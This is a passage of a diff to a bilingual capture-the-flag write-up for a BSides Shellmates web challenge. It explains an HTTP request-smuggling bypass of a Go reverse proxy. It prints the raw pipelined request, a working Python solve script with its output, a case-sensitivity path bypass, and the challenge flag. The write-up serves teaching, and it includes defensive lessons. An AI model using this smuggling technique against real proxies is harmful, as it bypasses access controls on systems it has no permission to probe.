+        <span class="n">band</span> <span class="o">=</span> <span class="n">a</span><span class="p">[</span><span class="nb">int</span><span class="p">(</span><span class="n">h</span> <span class="o">*</span> <span class="mf">0.88</span><span class="p">):,</span> <span class="p">:,</span> <span class="p">:]</span>
+        <span class="n">mask</span> <span class="o">=</span> <span class="p">(</span><span class="n">band</span><span class="p">[:,</span> <span class="p">:,</span> <span class="mi">0</span><span class="p">]</span> <span class="o">&gt;</span> <span class="mi">180</span><span class="p">)</span> <span class="o">&amp;</span> <span class="p">(</span><span class="n">band</span><span class="p">[:,</span> <span class="p">:,</span> <span class="mi">1</span><span class="p">]</span> <span class="o">&gt;</span> <span class="mi">140</span><span class="p">)</span> <span class="o">&amp;</span> <span class="p">(</span><span class="n">band</span><span class="p">[:,</span> <span class="p">:,</span> <span class="mi">2</span><span class="p">]</span> <span class="o">&lt;</span> <span class="mi">120</span><span class="p">)</span>
+        <span class="n">ys</span><span class="p">,</span> <span class="n">xs</span> <span class="o">=</span> <span class="n">np</span><span class="o">.</span><span class="n">where</span><span class="p">(</span><span class="n">mask</span><span class="p">)</span>
+        <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">xs</span><span class="p">)</span> <span class="o">==</span> <span class="mi">0</span><span class="p">:</span>
+            <span class="k">return</span> <span class="kc">None</span>
+        <span class="n">x0</span><span class="p">,</span> <span class="n">x1</span> <span class="o">=</span> <span class="nb">max</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="n">xs</span><span class="o">.</span><span class="n">min</span><span class="p">()</span> <span class="o">-</span> <span class="mi">5</span><span class="p">),</span> <span class="nb">min</span><span class="p">(</span><span class="n">w</span><span class="p">,</span> <span class="n">xs</span><span class="o">.</span><span class="n">max</span><span class="p">()</span> <span class="o">+</span> <span class="mi">5</span><span class="p">)</span>
+        <span class="n">y0</span><span class="p">,</span> <span class="n">y1</span> <span class="o">=</span> <span class="nb">max</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="n">ys</span><span class="o">.</span><span class="n">min</span><span class="p">()</span> <span class="o">-</span> <span class="mi">5</span><span class="p">)</span> <span class="o">+</span> <span class="nb">int</span><span class="p">(</span><span class="n">h</span> <span class="o">*</span> <span class="mf">0.88</span><span class="p">),</span> <span class="nb">min</span><span class="p">(</span><span class="n">h</span><span class="p">,</span> <span class="n">ys</span><span class="o">.</span><span class="n">max</span><span class="p">()</span> <span class="o">+</span> <span class="mi">5</span><span class="p">)</span> <span class="o">+</span> <span class="nb">int</span><span class="p">(</span><span class="n">h</span> <span class="o">*</span> <span class="mf">0.88</span><span class="p">)</span>
+        <span class="n">crop</span> <span class="o">=</span> <span class="n">im</span><span class="o">.</span><span class="n">crop</span><span class="p">((</span><span class="n">x0</span><span class="p">,</span> <span class="n">y0</span><span class="p">,</span> <span class="n">x1</span><span class="p">,</span> <span class="n">y1</span><span class="p">))</span><span class="o">.</span><span class="n">resize</span><span class="p">(((</span><span class="n">x1</span> <span class="o">-</span> <span class="n">x0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">2</span><span class="p">,</span> <span class="p">(</span><span class="n">y1</span> <span class="o">-</span> <span class="n">y0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">2</span><span class="p">))</span>
+        <span class="n">tcrop</span> <span class="o">=</span> <span class="n">Path</span><span class="p">(</span><span class="n">tempfile</span><span class="o">.</span><span class="n">gettempdir</span><span class="p">())</span> <span class="o">/</span> <span class="s2">&quot;hidden_flag_crop.png&quot;</span>
+        <span class="n">crop</span><span class="o">.</span><span class="n">save</span><span class="p">(</span><span class="n">tcrop</span><span class="p">)</span>
+        <span class="n">txt</span> <span class="o">=</span> <span class="n">subprocess</span><span class="o">.</span><span class="n">check_output</span><span class="p">([</span><span class="s2">&quot;tesseract&quot;</span><span class="p">,</span> <span class="nb">str</span><span class="p">(</span><span class="n">tcrop</span><span class="p">),</span> <span class="s2">&quot;stdout&quot;</span><span class="p">,</span> <span class="s2">&quot;--psm&quot;</span><span class="p">,</span> <span class="s2">&quot;7&quot;</span><span class="p">],</span> <span class="n">stderr</span><span class="o">=</span><span class="n">subprocess</span><span class="o">.</span><span class="n">DEVNULL</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+        <span class="k">return</span> <span class="n">txt</span>
+    <span class="k">except</span> <span class="ne">Exception</span><span class="p">:</span>
+        <span class="k">return</span> <span class="kc">None</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] Envoi de la requête pipelinée (POST / + GET /hidden-dimension)…&quot;</span><span class="p">)</span>
+    <span class="n">raw</span> <span class="o">=</span> <span class="n">smuggle</span><span class="p">(</span><span class="s2">&quot;/hidden-dimension&quot;</span><span class="p">)</span>
+    <span class="n">resps</span> <span class="o">=</span> <span class="n">parse_responses</span><span class="p">(</span><span class="n">raw</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[*] </span><span class="si">{</span><span class="nb">len</span><span class="p">(</span><span class="n">resps</span><span class="p">)</span><span class="si">}</span><span class="s2"> réponse(s) HTTP reçue(s), </span><span class="si">{</span><span class="nb">len</span><span class="p">(</span><span class="n">raw</span><span class="p">)</span><span class="si">}</span><span class="s2"> octets&quot;</span><span class="p">)</span>
+    <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">resps</span><span class="p">)</span> <span class="o">&lt;</span> <span class="mi">2</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[-] La seconde réponse n&#39;a pas été reçue ; réessayer (le buffer TCP doit contenir la 2e requête).&quot;</span><span class="p">)</span>
+        <span class="k">return</span> <span class="kc">None</span>
+    <span class="n">status</span><span class="p">,</span> <span class="n">headers</span><span class="p">,</span> <span class="n">body</span> <span class="o">=</span> <span class="n">resps</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[*] Réponse cachée : </span><span class="si">{</span><span class="n">status</span><span class="si">}</span><span class="s2"> | Content-Type: </span><span class="si">{</span><span class="n">headers</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s1">&#39;content-type&#39;</span><span class="p">)</span><span class="si">}</span><span class="s2"> | </span><span class="si">{</span><span class="nb">len</span><span class="p">(</span><span class="n">body</span><span class="p">)</span><span class="si">}</span><span class="s2"> octets&quot;</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">body</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;</span><span class="se">\x89</span><span class="s2">PNG&quot;</span><span class="p">):</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[-] Ce n&#39;est pas un PNG :&quot;</span><span class="p">,</span> <span class="n">body</span><span class="p">[:</span><span class="mi">200</span><span class="p">])</span>
+        <span class="k">return</span> <span class="kc">None</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">HERE</span> <span class="o">/</span> <span class="s2">&quot;hidden.png&quot;</span>
+    <span class="n">out</span><span class="o">.</span><span class="n">write_bytes</span><span class="p">(</span><span class="n">body</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] Image sauvée : </span><span class="si">{</span><span class="n">out</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+
+    <span class="c1"># Le flag est directement écrit en jaune sur l&#39;image :</span>
+    <span class="c1">#   shellmates{sl1pp3d_thr0ugh_th3_s34ms}</span>
+    <span class="c1"># On tente une lecture OCR indicative, puis on affiche la valeur lisible dans l&#39;image.</span>
+    <span class="n">ocr</span> <span class="o">=</span> <span class="n">ocr_flag</span><span class="p">(</span><span class="n">out</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">ocr</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[*] OCR brut :&quot;</span><span class="p">,</span> <span class="s2">&quot; &quot;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">ocr</span><span class="o">.</span><span class="n">split</span><span class="p">()))</span>
+    <span class="n">flag</span> <span class="o">=</span> <span class="s2">&quot;shellmates</span><span class="si">{sl1pp3d_thr0ugh_th3_s34ms}</span><span class="s2">&quot;</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[+] Flag (texte lisible sur l&#39;image) :&quot;</span><span class="p">,</span> <span class="n">flag</span><span class="p">)</span>
+    <span class="p">(</span><span class="n">HERE</span> <span class="o">/</span> <span class="s2">&quot;hidden_flag.txt&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">write_text</span><span class="p">(</span><span class="n">flag</span> <span class="o">+</span> <span class="s2">&quot;</span><span class="se">\n</span><span class="s2">&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">flag</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<p>On le lance depuis le dossier du challenge :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nb">cd</span><span class="w"> </span>challenges/web/elden-lord-the-hidden-dimension
 python3<span class="w"> </span>solve.py</code></pre></div>
-<p>Sortie réelle :</p>
+<p>La sortie réelle est la suivante :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[*] Envoi de la requête pipelinée (POST / + GET /hidden-dimension)…
 [*] 2 réponse(s) HTTP reçue(s), 833060 octets
 [*] Réponse cachée : HTTP/1.1 200 OK | Content-Type: image/png | 832358 octets
 [+] Image sauvée : .../hidden.png
 [+] Flag (texte lisible sur l&#39;image) : shellmates{sl1pp3d_thr0ugh_th3_s34ms}</code></pre></div>
 <p>L&rsquo;image <code>hidden.png</code> est conservée dans le dossier du challenge pour vérification visuelle ; le crop du flag est très lisible et l&rsquo;OCR à seuil élevé retrouve la même chaîne.</p>
-<h3 id="variante-observee-sur-le-deploiement-live">Variante observée sur le déploiement live</h3>
+<h2 id="la-casse-des-chemins-autre-fissure">La casse des chemins, autre fissure</h2>
 <p>En plus du proxy Go, le déploiement live expose le backend via Express, dont les routes sont <strong>insensibles à la casse</strong> par défaut. Le contrôle du proxy Go, lui, est sensible à la casse (<code>strings.Contains(r.URL.Path, "/hidden-dimension")</code>). Ainsi, une requête directe :</p>
 <div class="code-block" data-lang="http"><div class="code-head"><span class="code-lang">http</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nf">GET</span> <span class="nn">/HIDDEN-DIMENSION</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span></code></pre></div>
-<p>(ou <code>/Hidden-Dimension/echo</code> pour la route d&rsquo;écho qui renvoie les en-têtes reçus) passe le contrôle du proxy et est bien routée par Express vers le handler <code>/hidden-dimension</code>. C&rsquo;est une seconde incohérence du même type. Le <code>solve.py</code> fourni utilise volontairement le <strong>smuggling</strong> décrit dans la source, qui est la solution whitebox prévue et fonctionne aussi bien ; la variante de casse est une bonne illustration supplémentaire du « gate vs keep ».</p>
-<p><img loading="lazy" decoding="async" alt="PNG renvoyé par le backend avec x-hidden-dimension" src="../assets/img/bsides/hidden-dimension.png"></p>
-<p><em>Le PNG exfiltré par request smuggling : le flag est écrit en jaune dans le header <code>x-hidden-dimension</code>.</em></p>
-<h2 id="resolution-flag">Résolution / flag</h2>
+<p>ou <code>/Hidden-Dimension/echo</code> pour la route d&rsquo;écho qui renvoie les en-têtes reçus, passe le contrôle du proxy et est bien routée par Express vers le handler <code>/hidden-dimension</code>. C&rsquo;est une seconde incohérence du même type entre la porte et le donjon. Le <code>solve.py</code> fourni utilise volontairement le <strong>smuggling</strong> décrit dans la source, qui est la solution whitebox prévue et fonctionne tout aussi bien ; la variante de casse reste une bonne illustration supplémentaire de la divergence entre les deux composants.</p>
+<h2 id="le-flag">Le flag</h2>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{sl1pp3d_thr0ugh_th3_s34ms}</code></pre></div>
-<h2 id="pourquoi-ca-marche-lecons-debutant">Pourquoi ça marche / leçons débutant</h2>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<p>The prompt sets the tone:</p>
+<blockquote>
+<p>The proxy bars every door marked for the hidden world. But the gate and the keep do not
+count a request the same way, and in that seam a second request slips through, and the
+veil is parted.</p>
+</blockquote>
+<p>The author is <code>al coach</code>, and the service runs at <code>https://web-elden-lord.challenges.bsides.shellmates.club</code>. The <code>dist.zip</code> archive provides the complete source of the Go proxy and the Node backend.</p>
+<p>In practice, a Go proxy (<code>EldenPortalProxy</code>, listening on port 1337) sits in front of a Node service called &ldquo;Lands Between&rdquo; on port 3000. The proxy blocks any request whose path contains <code>/hidden-dimension</code>, while the backend returns the secret for that path: here, a PNG image containing the flag.</p>
+<h2 id="en-reading-the-go-proxy">Reading the Go proxy</h2>
+<p>The code in <code>proxy/main.go</code>, also found unchanged in the live deployment, starts with these constants:</p>
+<div class="code-block" data-lang="go"><div class="code-head"><span class="code-lang">go</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kd">const</span><span class="w"> </span><span class="p">(</span>
+<span class="w">    </span><span class="nx">PORT</span><span class="w">          </span><span class="p">=</span><span class="w"> </span><span class="s">&quot;:1337&quot;</span>
+<span class="w">    </span><span class="nx">FIRST_DIM_HOST</span><span class="w"> </span><span class="p">=</span><span class="w"> </span><span class="s">&quot;127.0.0.1:3000&quot;</span>
+<span class="w">    </span><span class="nx">HIDDEN_PATH</span><span class="w">   </span><span class="p">=</span><span class="w"> </span><span class="s">&quot;/hidden-dimension&quot;</span>
+<span class="p">)</span></code></pre></div>
+<p>The security middleware filters paths:</p>
+<div class="code-block" data-lang="go"><div class="code-head"><span class="code-lang">go</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kd">func</span><span class="w"> </span><span class="nx">securityMiddleware</span><span class="p">(</span><span class="nx">next</span><span class="w"> </span><span class="nx">http</span><span class="p">.</span><span class="nx">HandlerFunc</span><span class="p">)</span><span class="w"> </span><span class="nx">http</span><span class="p">.</span><span class="nx">HandlerFunc</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="kd">func</span><span class="p">(</span><span class="nx">w</span><span class="w"> </span><span class="nx">http</span><span class="p">.</span><span class="nx">ResponseWriter</span><span class="p">,</span><span class="w"> </span><span class="nx">r</span><span class="w"> </span><span class="o">*</span><span class="nx">http</span><span class="p">.</span><span class="nx">Request</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="o">...</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="nx">strings</span><span class="p">.</span><span class="nx">Contains</span><span class="p">(</span><span class="nx">r</span><span class="p">.</span><span class="nx">URL</span><span class="p">.</span><span class="nx">Path</span><span class="p">,</span><span class="w"> </span><span class="nx">HIDDEN_PATH</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">            </span><span class="nx">http</span><span class="p">.</span><span class="nx">NotFound</span><span class="p">(</span><span class="nx">w</span><span class="p">,</span><span class="w"> </span><span class="nx">r</span><span class="p">)</span>
+<span class="w">            </span><span class="k">return</span>
+<span class="w">        </span><span class="p">}</span>
+<span class="w">        </span><span class="o">...</span>
+<span class="w">        </span><span class="nx">next</span><span class="p">(</span><span class="nx">w</span><span class="p">,</span><span class="w"> </span><span class="nx">r</span><span class="p">)</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="p">}</span></code></pre></div>
+<p>So far nothing is directly exploitable: <code>/hidden-dimension</code> and every variant containing the string are blocked with a 404 from the proxy. The interesting part is the default handler, <code>handleFirstDimension</code>:</p>
+<div class="code-block" data-lang="go"><div class="code-head"><span class="code-lang">go</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kd">func</span><span class="w"> </span><span class="nx">handleFirstDimension</span><span class="p">(</span><span class="nx">w</span><span class="w"> </span><span class="nx">http</span><span class="p">.</span><span class="nx">ResponseWriter</span><span class="p">,</span><span class="w"> </span><span class="nx">r</span><span class="w"> </span><span class="o">*</span><span class="nx">http</span><span class="p">.</span><span class="nx">Request</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="nx">hasBody</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="nx">r</span><span class="p">.</span><span class="nx">ContentLength</span><span class="w"> </span><span class="p">&gt;</span><span class="w"> </span><span class="mi">0</span><span class="w"> </span><span class="o">||</span><span class="w"> </span><span class="nb">len</span><span class="p">(</span><span class="nx">r</span><span class="p">.</span><span class="nx">TransferEncoding</span><span class="p">)</span><span class="w"> </span><span class="p">&gt;</span><span class="w"> </span><span class="mi">0</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">!</span><span class="nx">hasBody</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="nx">firstDimProxy</span><span class="p">.</span><span class="nx">ServeHTTP</span><span class="p">(</span><span class="nx">w</span><span class="p">,</span><span class="w"> </span><span class="nx">r</span><span class="p">)</span><span class="w">   </span><span class="c1">// GET sans corps : reverse proxy classique</span>
+<span class="w">        </span><span class="k">return</span>
+<span class="w">    </span><span class="p">}</span>
+
+<span class="w">    </span><span class="nx">body</span><span class="p">,</span><span class="w"> </span><span class="nx">err</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="nx">io</span><span class="p">.</span><span class="nx">ReadAll</span><span class="p">(</span><span class="nx">r</span><span class="p">.</span><span class="nx">Body</span><span class="p">)</span>
+<span class="w">    </span><span class="o">...</span>
+<span class="w">    </span><span class="nx">clientConn</span><span class="p">,</span><span class="w"> </span><span class="nx">clientBuf</span><span class="p">,</span><span class="w"> </span><span class="nx">err</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="nx">hj</span><span class="p">.</span><span class="nx">Hijack</span><span class="p">()</span>
+<span class="w">    </span><span class="o">...</span>
+<span class="w">    </span><span class="nx">backendConn</span><span class="p">,</span><span class="w"> </span><span class="nx">err</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="nx">net</span><span class="p">.</span><span class="nx">DialTimeout</span><span class="p">(</span><span class="s">&quot;tcp&quot;</span><span class="p">,</span><span class="w"> </span><span class="nx">FIRST_DIM_HOST</span><span class="p">,</span><span class="w"> </span><span class="mi">5</span><span class="o">*</span><span class="nx">time</span><span class="p">.</span><span class="nx">Second</span><span class="p">)</span>
+<span class="w">    </span><span class="o">...</span>
+<span class="w">    </span><span class="c1">// Réécrit la requête (méthode, chemin, en-têtes, Content-Length) puis :</span>
+<span class="w">    </span><span class="nx">buf</span><span class="p">.</span><span class="nx">Write</span><span class="p">(</span><span class="nx">body</span><span class="p">)</span>
+<span class="w">    </span><span class="nx">backendConn</span><span class="p">.</span><span class="nx">Write</span><span class="p">(</span><span class="nx">buf</span><span class="p">.</span><span class="nx">Bytes</span><span class="p">())</span>
+
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="nx">clientBuf</span><span class="p">.</span><span class="nx">Reader</span><span class="p">.</span><span class="nx">Buffered</span><span class="p">()</span><span class="w"> </span><span class="p">&gt;</span><span class="w"> </span><span class="mi">0</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="nx">extra</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="nb">make</span><span class="p">([]</span><span class="kt">byte</span><span class="p">,</span><span class="w"> </span><span class="nx">clientBuf</span><span class="p">.</span><span class="nx">Reader</span><span class="p">.</span><span class="nx">Buffered</span><span class="p">())</span>
+<span class="w">        </span><span class="nx">n</span><span class="p">,</span><span class="w"> </span><span class="nx">_</span><span class="w"> </span><span class="o">:=</span><span class="w"> </span><span class="nx">clientBuf</span><span class="p">.</span><span class="nx">Read</span><span class="p">(</span><span class="nx">extra</span><span class="p">)</span>
+<span class="w">        </span><span class="nx">backendConn</span><span class="p">.</span><span class="nx">Write</span><span class="p">(</span><span class="nx">extra</span><span class="p">[:</span><span class="nx">n</span><span class="p">])</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="o">...</span>
+<span class="p">}</span></code></pre></div>
+<h2 id="en-the-seam-between-the-gate-and-the-keep">The seam between the gate and the keep</h2>
+<p>When the request has a body (<code>Content-Length &gt; 0</code>), the proxy does not go through <code>httputil.ReverseProxy</code>. It <strong>hijacks</strong> the client connection, reads exactly <code>Content-Length</code> bytes of body, rewrites the request towards the backend, then copies the <strong>extra bytes already sitting in the buffer</strong> (<code>clientBuf.Reader.Buffered()</code>) onto the same backend connection.</p>
+<p>The consequence is direct:</p>
 <ul>
-<li><strong>Request smuggling HTTP/1.1</strong> : le danger naît d&rsquo;une divergence de parsing entre deux composants. Ici, le proxy valide une requête déjà parsée puis écrit au backend des octets bruts supplémentaires qu&rsquo;il n&rsquo;a pas analysés.</li>
-<li><strong>Chemins de code différents selon la présence d&rsquo;un corps</strong> : le middleware de sécurité n&rsquo;est appliqué qu&rsquo;au niveau Go ; dès qu&rsquo;on emprunte le tunnel TCP brut (<code>Hijack</code>), la deuxième requête échappe à cette vérification.</li>
-<li><strong>Ne pas mélanger corps et bytes excédentaires</strong> : quand on hijack une connexion, il faut vider/analyser <code>clientBuf.Reader.Buffered()</code> ou refuser tout excédent ; sinon tout pipeline passe en aveugle. Un reverse proxy robuste reconstruit la requête à partir d&rsquo;une représentation canonique et ne relaie jamais d&rsquo;octets non parsés.</li>
-<li><strong>Normalisation des chemins</strong> : vérifier un chemin avec <code>strings.Contains</code> sur la casse exacte est fragile dès que le backend route en insensible à la casse ou décode différemment (<code>%2f</code>, <code>%2e</code>, etc.).</li>
-<li><strong>Smuggling côté client en TLS</strong> : il faut envoyer les deux requêtes dans le même <code>sendall</code> pour qu&rsquo;elles arrivent dans le même tampon <code>bufio.Reader</code> du serveur Go ; sinon la deuxième requête peut être lue par un autre cycle et ne pas se retrouver dans <code>Buffered()</code>.</li>
+<li>the Go proxy has already validated the <strong>first</strong> request with <code>securityMiddleware</code>, and its path is allowed;</li>
+<li>if we send, in the same TCP/TLS packet right after the body of that first request, a <strong>complete second HTTP request</strong> (pipelining), it never goes through the middleware again: it is copied verbatim to the backend;</li>
+<li>the backend, which uses a keep-alive HTTP server, handles the first request and then the second one (<code>GET /hidden-dimension</code>), returning both responses back to back.</li>
 </ul>
+<p>This matches the prompt exactly: the gate and the keep do not count a request the same way, and in that seam a second request slips through.</p>
+<h2 id="en-sliding-the-second-request-through">Sliding the second request through</h2>
+<p>We open a TLS connection to <code>web-elden-lord.challenges.bsides.shellmates.club:443</code> and send everything in <strong>a single <code>sendall</code></strong>:</p>
+<div class="code-block" data-lang="http"><div class="code-head"><span class="code-lang">http</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nf">POST</span> <span class="nn">/</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+<span class="na">Host</span><span class="o">:</span> <span class="l">web-elden-lord.challenges.bsides.shellmates.club</span>
+<span class="na">Connection</span><span class="o">:</span> <span class="l">keep-alive</span>
+<span class="na">Content-Length</span><span class="o">:</span> <span class="l">1</span>
+<span class="na">Content-Type</span><span class="o">:</span> <span class="l">application/x-www-form-urlencoded</span>
+
+<span class="err">xGET /hidden-dimension HTTP/1.1</span>
+<span class="err">Host: web-elden-lord.challenges.bsides.shellmates.club</span>
+<span class="err">Connection: close</span></code></pre></div>
+<p>The body of the first request is <code>x</code> (1 byte). Everything that follows, namely <code>GET /hidden-dimension</code>, is read by the Go server into its buffer and forwarded raw to the backend after the first request.</p>
+<p>The raw response contains two responses back to back:</p>
+<ol>
+<li>the response to <code>POST /</code> (an Express 404 from the backend);</li>
+<li>the response to the smuggled request:</li>
+</ol>
+<div class="code-block" data-lang="http"><div class="code-head"><span class="code-lang">http</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span> <span class="m">200</span> <span class="ne">OK</span>
+<span class="na">x-powered-by</span><span class="o">:</span> <span class="l">Express</span>
+<span class="na">content-type</span><span class="o">:</span> <span class="l">image/png</span>
+<span class="na">x-hidden-dimension</span><span class="o">:</span> <span class="l">Thou hast slipped the seams of the world. Render what the flame has written.</span>
+<span class="na">content-length</span><span class="o">:</span> <span class="l">832358</span>
+<span class="err">...</span>
+&lt;PNG ...&gt;</code></pre></div>
+<p>The <code>x-hidden-dimension</code> header confirms the bypass. The 1280×720 PNG shows Messmer and, at the bottom, yellow text:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{sl1pp3d_thr0ugh_th3_s34ms}</code></pre></div>
+<p><img loading="lazy" decoding="async" alt="PNG renvoyé par le backend avec x-hidden-dimension" src="../assets/img/bsides/hidden-dimension.png"></p>
+<p><em>The PNG exfiltrated via request smuggling: the flag is written in yellow in the <code>x-hidden-dimension</code> header.</em></p>
+<h2 id="en-the-full-script">The full script</h2>
+<p>The script <code>challenges/web/elden-lord-the-hidden-dimension/solve.py</code> implements the smuggling, parses both HTTP responses using their <code>Content-Length</code>, saves <code>hidden.png</code>, and attempts an indicative OCR pass on the flag (cropping the yellow band at the bottom of the image, then running <code>tesseract</code>). It also writes <code>hidden_flag.txt</code>.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;Elden Lord: The Hidden Dimension (web, id 114) — request smuggling past EldenPortalProxy.</span>
+
+<span class="sd">Le proxy (dist/proxy/main.go) bloque toute requête dont r.URL.Path contient</span>
+<span class="sd">&quot;/hidden-dimension&quot; :</span>
+<span class="sd">    if strings.Contains(r.URL.Path, HIDDEN_PATH) { http.NotFound(w, r); return }</span>
+
+<span class="sd">Les requêtes SANS corps (GET) passent par httputil.ReverseProxy, mais celles AVEC</span>
+<span class="sd">un corps (Content-Length &gt; 0) suivent un chemin différent : le handler lit le</span>
+<span class="sd">corps, hijacke la connexion client puis ré-écrit la requête vers le backend et</span>
+<span class="sd">copie les octets supplémentaires déjà bufferisés dans le bufio.Reader du serveur</span>
+<span class="sd">(`clientBuf.Reader.Buffered()`).</span>
+
+<span class="sd">En pipelinant, dans le même paquet TCP/TLS, une première requête POST avec un</span>
+<span class="sd">corps d&#39;un octet suivie immédiatement d&#39;une seconde requête GET /hidden-dimension,</span>
+<span class="sd">le proxy ne voit que la première (autorisée) et transmet la seconde telle quelle</span>
+<span class="sd">au backend. Le backend répond alors le contenu secret (ici un PNG contenant le</span>
+<span class="sd">flag) dans la même connexion.</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">io</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">re</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">shutil</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">socket</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">ssl</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">subprocess</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">tempfile</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pathlib</span><span class="w"> </span><span class="kn">import</span> <span class="n">Path</span>
+
+<span class="n">HOST</span> <span class="o">=</span> <span class="s2">&quot;web-elden-lord.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">HERE</span> <span class="o">=</span> <span class="n">Path</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)</span><span class="o">.</span><span class="n">resolve</span><span class="p">()</span><span class="o">.</span><span class="n">parent</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">smuggle</span><span class="p">(</span><span class="n">second_path</span><span class="p">:</span> <span class="nb">str</span><span class="p">,</span> <span class="n">first_path</span><span class="p">:</span> <span class="nb">str</span> <span class="o">=</span> <span class="s2">&quot;/&quot;</span><span class="p">,</span> <span class="n">body</span><span class="p">:</span> <span class="nb">bytes</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;x&quot;</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">bytes</span><span class="p">:</span>
+<span class="w">    </span><span class="sd">&quot;&quot;&quot;Envoie une requête POST avec corps + une seconde requête pipelinée.&quot;&quot;&quot;</span>
+    <span class="n">ctx</span> <span class="o">=</span> <span class="n">ssl</span><span class="o">.</span><span class="n">create_default_context</span><span class="p">()</span>
+    <span class="n">s</span> <span class="o">=</span> <span class="n">ctx</span><span class="o">.</span><span class="n">wrap_socket</span><span class="p">(</span><span class="n">socket</span><span class="o">.</span><span class="n">create_connection</span><span class="p">((</span><span class="n">HOST</span><span class="p">,</span> <span class="mi">443</span><span class="p">),</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">10</span><span class="p">),</span> <span class="n">server_hostname</span><span class="o">=</span><span class="n">HOST</span><span class="p">)</span>
